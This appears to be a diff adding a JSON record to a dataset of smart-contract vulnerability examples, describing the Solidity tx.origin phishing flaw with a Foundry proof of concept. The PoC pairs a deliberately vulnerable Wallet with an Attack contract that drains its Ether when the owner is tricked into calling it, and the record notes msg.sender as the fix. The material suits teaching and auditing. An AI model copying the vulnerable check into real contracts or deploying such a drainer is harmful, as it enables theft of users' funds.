@@ -1,0 +1,22 @@
+{
+  "id": "defivuln_txorigin_phishing",
+  "slug": "txoriginphishin_txoriginphishin",
+  "vuln_type": "Txorigin - Phishing",
+  "protocol_name": "txorigin - phishing",
+  "attack_date": "2026-04-13",
+  "tags": [
+    "DeFiVulnLabs",
+    "defivulnlabs",
+    "vulnerability-example",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "tx.origin is a global variable in Solidity; using this variable for authentication in a smart contract makes the contract vulnerable to phishing attacks. Scenario: Wallet is a simple contract where only the owner should be able to transfer Ether to another address. Wallet.transfer() uses tx.origin to check that the caller is the owner. Let's see how we can hack this contract What happened? Alice was tricked into calling Attack.attack(). Inside Attack.attack(), it requested a transfer of all fund",
+  "poc_template": "// SPDX-License-Identifier: MIT\npragma solidity ^0.8.15;\n\nimport \"forge-std/Test.sol\";\n\n/*\nName: Insecure tx.origin Vulnerability\n\nDescription:\ntx.origin is a global variable in Solidity; using this variable for authentication in \na smart contract makes the contract vulnerable to phishing attacks.\n\nScenario:\nWallet is a simple contract where only the owner should be able to transfer\nEther to another address. Wallet.transfer() uses tx.origin to check that the\ncaller is the owner. Let's see how we can hack this contract\n\nWhat happened?\nAlice was tricked into calling Attack.attack(). Inside Attack.attack(), it\nrequested a transfer of all funds in Alice's wallet to Eve's address.\nSince tx.origin in Wallet.transfer() is equal to Alice's address,\nit authorized the transfer. The wallet transferred all Ether to Eve.\n\nMitigation:\nIt is advisable to use msg.sender.\n\nREF:\nhttps://hackernoon.com/hacking-solidity-contracts-using-txorigin-for-authorization-are-vulnerable-to-phishing\n*/\n\ncontract ContractTest is Test {\n    Wallet WalletContract;\n    Attack AttackerContract;\n\n    function testtxorigin() public {\n        address alice = vm.addr(1);\n        address eve = vm.addr(2);\n        vm.deal(address(alice), 10 ether);\n        vm.deal(address(eve), 1 ether);\n        vm.prank(alice);\n        WalletContract = new Wallet{value: 10 ether}(); //Alice deploys Wallet with 10 Ether\n        console.log(\"Owner of wallet contract\", WalletContract.owner());\n        vm.prank(eve);\n        AttackerContract = new Attack(WalletContract); //Eve deploys Attack with the address of Alice's Wallet contract.\n        console.log(\"Owner of attack contract\", AttackerContract.owner());\n        console.log(\"Eve of balance\", address(eve).balance);\n\n        vm.prank(alice, alice);\n        AttackerContract.attack(); // Eve tricks Alice to call AttackerContract.attack()\n        console.log(\"tx origin address\", tx.origin);\n        console.log(\"msg.sender address\", msg.sender);\n        console.log(\"Eve of balance\", address(eve).balance);\n    }\n\n    receive() external payable {}\n}\n\ncontract Wallet {\n    address public owner;\n\n    constructor() payable {\n        owner = msg.sender;\n    }\n\n    function transfer(address payable _to, uint _amount) public {\n        // check with msg.sender instead of tx.origin\n        require(tx.origin == owner, \"Not owner\");\n\n        (bool sent, ) = _to.call{value: _amount}(\"\");\n        require(sent, \"Failed to send Ether\");\n    }\n}\n\ncontract Attack {\n    address payable public owner;\n    Wallet wallet;\n\n    constructor(Wallet _wallet) {\n        wallet = Wallet(_wallet);\n        owner = payable(msg.sender);\n    }\n\n    function attack() public {\n        wallet.transfer(owner, address(wallet).balance);\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiVulnLabs",
+    "sol_path": "src/test/txorigin.sol",
+    "mitigation": "It is advisable to use msg.sender. REF: https://hackernoon.com/hacking-solidity-contracts-using-txorigin-for-authorization-are-vulnerable-to-phishing"
+  }
+}
